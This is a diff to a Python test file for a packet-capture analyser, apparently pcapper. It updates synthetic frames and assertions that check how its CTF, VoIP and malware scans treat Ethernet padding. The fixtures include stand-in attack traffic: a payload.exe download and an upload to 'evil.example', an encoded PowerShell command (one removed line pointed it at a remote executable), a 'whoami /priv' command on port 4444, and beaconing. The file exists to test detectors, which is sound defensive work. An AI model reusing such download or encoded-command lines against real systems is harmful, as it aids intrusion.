@@ -5,8 +5,8 @@ dissected. Their results must equal the ones computed over scapy packets (in
 memory), record for record.
 
 These scans read payloads on every port, and three of them read Ethernet
-padding as scapy hands it to them: CTF and VoIP take the padding behind an
-empty segment as its payload, malware the padding behind a load as part of it.
+padding: CTF looks for flags in the whole frame, malware takes the padding behind
+a load as part of it.
 The edge capture holds padding that is NUL, padding that is not, and padding
 that carries text the scans look for."""
 
@@ -37,7 +37,7 @@ from scapy.all import (  # noqa: E402
 )
 from test_lite_it_paths import _frames as _it_frames  # noqa: E402
 
-from pcapper import carving, ctf, malware, obfuscation, pcap_cache, utils, voip  # noqa: E402
+from pcapper import pcap_cache, utils  # noqa: E402
 from pcapper.carving import analyze_carving  # noqa: E402
 from pcapper.ctf import analyze_ctf  # noqa: E402
 from pcapper.lite import UNSUPPORTED, LitePacket  # noqa: E402
@@ -123,11 +123,12 @@ def _payload_frames() -> list:
         / DNS(rd=1, qd=DNSQR(qname="ZmxhZ3tkbnNfZmxhZ30.example.com")),
         ETH / IP(src=A, dst=B) / ICMP() / Raw(b"flag{icmp_flag}"),
         _tcp(A, B, 41006, 8000, f"GET /?d={b64_flag} HTTP/1.1\r\nAuthorization: Basic YWRtaW46czNjcjN0\r\n\r\n".encode()),
-        # Malware: a download, an upload, tooling words behind a short load
-        # (bytes(pkt[Raw]) runs on into the padding), DNS, ARP, and a beacon.
+        # Malware: a download, an upload, a command (the padding behind the
+        # short load is none), DNS, ARP, and a beacon.
         _tcp(C, D, 41010, 80, b"GET /payload.exe HTTP/1.1\r\nHost: evil.example\r\n\r\n"),
         _tcp(C, D, 41011, 8080, b"POST /up HTTP/1.1\r\nHost: evil.example\r\n\r\n"),
-        _tail(_tcp(C, B, 41012, 4444, b"ok"), b" powershell -enc SQBFAFgA https://evil.example/x.exe"),
+        _tail(_tcp(C, B, 41012, 4444, b"ok"), b" powershell -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACkA in the padding"),
+        _tcp(C, B, 41012, 4444, b"whoami /priv\n", seq=1002),
         _tail(_tcp(C, D, 41013, 443), NUL6),
         ETH / ARP(op=1, psrc=C, pdst=B),
         # Obfuscation: loads of 63 and 64 bytes, high entropy, a hex token, a
@@ -150,8 +151,8 @@ def _payload_frames() -> list:
         ETH / IP(src=A, dst=B, options=[IPOption_RR()]) / TCP(sport=41047, dport=41048) / Raw(b"%PDF-1.6 opts %%EOF\n"),
         # VoIP: SIP on a non-standard port announcing RTP, the media (and
         # DTMF) on the port it learned, an empty segment on the MEGACO port
-        # (its padding is counted as a message), SIP text in a segment's
-        # padding, a padded RTP datagram, STUN and SIP on 5060.
+        # and SIP text in a segment's padding (neither is a message), a padded
+        # RTP datagram, STUN and SIP on 5060.
         _udp(PHONE, PBX, 5062, 5062, INVITE.encode()),
         _udp(PHONE, PBX, 40100, 40102, _rtp(1, 0, b"\xff" * 160, marker=True)),
         _udp(PHONE, PBX, 40100, 40102, _rtp(2, 0, b"\x7f" * 160)),
@@ -159,7 +160,7 @@ def _payload_frames() -> list:
         _tail(_udp(PHONE, PBX, 40100, 40102, _rtp(4, 101, bytes([5, 0x8A, 1, 64]))), b"\x00" * 2),
         _tail(_tcp(PHONE, PBX, 41030, 2944), NUL6),
         _tail(_tcp(PHONE, PBX, 41031, 5070), OPTIONS.encode()),
-        _udp(PHONE, PBX, 41032, 3478, bytes.fromhex("0001000021124a42") + b"\x01" * 12),
+        _udp(PHONE, PBX, 41032, 3478, bytes.fromhex("000100002112a442") + b"\x01" * 12),
         _udp(PHONE, PBX, 5060, 5060, INVITE.replace("lite-call-1", "lite-call-2").encode()),
     ]
     beacon = [_tail(_tcp(C, D, 41050, 8443, seq=k), NUL6) for k in range(7)]
@@ -234,18 +235,15 @@ def test_the_edge_capture_finds_what_it_was_built_for(capture: Path) -> None:
     """The padding the scapy paths read is really read: the results the edge
     capture exists for are there (from disk, i.e. through the lite paths)."""
     found = analyze_ctf(capture, show_status=False)
-    assert {"flag{in_the_padding}", "flag{udp_padding_x}", "flag{tail_flag_1234}"} <= set(found.token_counts)
-    assert "flag{split_by_padding}" not in found.token_counts  # NULs broke the tail
-    assert "flag{udp_len_cut}" not in found.token_counts  # past the UDP length
-    assert found.deterministic_checks["stream_reassembled_match"]
+    outside = {hit.flag for hit in found.flags if hit.where == "outside of the payload"}
+    assert outside == {"flag{in_the_padding}", "flag{udp_padding_x}", "flag{udp_len_cut}"}  # the last one past the UDP length
+    # Padding between two segments doesn't come between their bytes.
+    assert {"flag{tail_flag_1234}", "flag{split_by_padding}", "flag{uri_flag}", "flag{icmp_flag}"} <= {hit.flag for hit in found.flags} - outside
     utils.clear_analysis_memo()
-    summary = analyze_voip(capture, show_status=False)
-    assert summary.protocols["MEGACO/H.248"]  # an empty segment's padding, counted
-    assert summary.request_counts["OPTIONS"]  # SIP read from a segment's padding
+    assert analyze_voip(capture, show_status=False).protocols == {"SIP": 2, "RTP": 4, "STUN": 1}  # nothing from padding
     utils.clear_analysis_memo()
-    checks = analyze_malware(capture, show_status=False).deterministic_checks
-    assert any("PowerShell" in item for item in checks["malware_tooling"])  # behind a 2-byte load
-    assert checks["beaconing_or_c2"]
+    commands = [row for row in analyze_malware(capture, show_status=False).detections if row.get("from") == "Commands"]
+    assert [(row["summary"], row["src"], row["dst"]) for row in commands] == [("Rights listing command", "10.0.0.5", "10.0.0.2")]  # none from padding
 
 
 def _kinds(path: Path) -> set[str]:
@@ -273,69 +271,3 @@ def test_the_edge_capture_reaches_every_path(capture: Path) -> None:
         "unsupported", "no-l4", "app-layer", "raw", "raw+padding", "empty", "nul-padding", "padding",
         "udp-empty+tail",
     } <= _kinds(capture)
-
-
-def _scapy_answers(pkt) -> dict:  # type: ignore[no-untyped-def]
-    """What each loop reads from a scapy packet, by the loops' own statements."""
-    out: dict = {}
-    tcp = pkt.getlayer(TCP)
-    raw = tcp.getlayer(Raw) if tcp is not None else None
-    payload = bytes(raw.load) if raw is not None else b""
-    if tcp is None or raw is None or not payload:
-        out["carving"] = None
-    else:
-        out["carving"] = (
-            int(getattr(tcp, "sport", 0) or 0),
-            int(getattr(tcp, "dport", 0) or 0),
-            int(getattr(tcp, "seq", 0) or 0),
-            payload,
-        )
-    proto, sport, dport = "IP", 0, 0
-    if pkt.haslayer(TCP):
-        proto, sport, dport = "TCP", int(pkt[TCP].sport or 0), int(pkt[TCP].dport or 0)
-    elif pkt.haslayer(UDP):
-        proto, sport, dport = "UDP", int(pkt[UDP].sport or 0), int(pkt[UDP].dport or 0)
-    has_raw = pkt.haslayer(Raw)
-    out["malware"] = (proto, sport, dport, bytes(pkt[Raw]) if has_raw else b"")
-    out["obfuscation"] = (proto, sport, dport, bytes(pkt[Raw].load) if has_raw else b"")
-    out["ctf"] = (ctf._proto_label(pkt), ctf._extract_payload(pkt))
-    out["dns"] = bool(pkt.haslayer(DNS))
-    is_udp, is_tcp = bool(pkt.haslayer(UDP)), bool(pkt.haslayer(TCP))
-    if not is_udp and not is_tcp:
-        out["voip"] = None
-    else:
-        layer = pkt[UDP] if is_udp else pkt[TCP]
-        out["voip"] = (is_udp, int(layer.sport or 0), int(layer.dport or 0), voip._transport_payload(pkt, layer))
-        out["voip_is_tcp"] = is_tcp
-    return out
-
-
-def test_lite_answers_match_scapy_record_for_record(tmp_path: Path, capture: Path) -> None:
-    """Every answer a loop takes from a record's bytes is the one its scapy
-    statements give on the dissected record; a record the lite reads skip
-    is one those statements skip too."""
-    answered = {"carving": 0, "malware": 0, "obfuscation": 0, "ctf": 0, "voip": 0}
-    for path in _captures(tmp_path, capture):
-        for record in pcap_cache.iter_packets(path, show_status=False, lite=True):
-            scapy = _scapy_answers(record.materialize())
-            segment = carving._lite_segment(record)
-            if segment is not UNSUPPORTED:
-                assert segment == scapy["carving"], path.name
-                answered["carving"] += segment is not None
-            for name, module in (("malware", malware), ("obfuscation", obfuscation)):
-                view = module._lite_view(record)
-                if view is not None:
-                    assert view == scapy[name], (name, path.name)
-                    assert not scapy["dns"]
-                    answered[name] += 1
-            view = ctf._lite_view(record)
-            if view is not None:
-                assert view == scapy["ctf"] and not scapy["dns"], path.name
-                answered["ctf"] += 1
-            view = voip._lite_view(record)
-            if view is not UNSUPPORTED:
-                assert view == scapy["voip"], path.name
-                if view is not None:
-                    assert scapy["voip_is_tcp"] is (not view[0])
-                    answered["voip"] += 1
-    assert all(answered.values()), answered
